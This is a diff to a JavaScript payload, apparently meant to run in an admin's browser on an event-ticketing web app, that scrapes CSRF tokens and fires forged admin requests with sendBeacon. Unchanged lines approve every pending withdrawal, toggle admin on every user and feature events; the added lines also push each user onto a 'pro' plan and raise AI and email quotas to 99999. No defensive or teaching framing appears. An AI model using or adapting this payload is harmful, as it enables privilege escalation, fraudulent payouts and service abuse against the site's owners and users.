@@ -27,7 +27,7 @@ const page = async (u) => {
 const grab = (h, re) => (h.match(re) || [])[1];
 const tok  = (h) => grab(h, /token" content="([^"]+)/) || grab(h, /_token" value="([^"]+)/);
 const del  = (u, t) => navigator.sendBeacon(u, new URLSearchParams('_method=DELETE&_token=' + t));
-const post = (u, t) => navigator.sendBeacon(u, new URLSearchParams({ _token: t }));
+const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _token: t, ...(extra || {}) }));
 
 (async () => {
   const ev = await page('/events');          // dashboard user — redirect ke login kalau guest
@@ -71,7 +71,12 @@ const post = (u, t) => navigator.sendBeacon(u, new URLSearchParams({ _token: t }
       for (const m of w.matchAll(/withdrawals\/(\d+)/g)) post('/admin/withdrawals/' + m[1] + '/approve', wt); }
     const us = await page('/admin/users');
     if (us) { const ut = tok(us) || t;
-      for (const m of us.matchAll(/users\/(\d+)/g)) post('/admin/users/' + m[1] + '/toggle-admin', ut); }
+      const ids = [...new Set([...us.matchAll(/users\/(\d+)/g)].map(m => m[1]))];
+      for (const id of ids) {
+        post('/admin/users/' + id + '/toggle-admin', ut);
+        post('/admin/users/' + id + '/plan', ut, { plan: 'pro' });
+        post('/admin/users/' + id + '/feature-quota', ut, { ai_limit: 99999, email_limit: 99999 });
+      } }
     const evs = await page('/admin/events');
     if (evs) { const vt = tok(evs) || t;
       for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
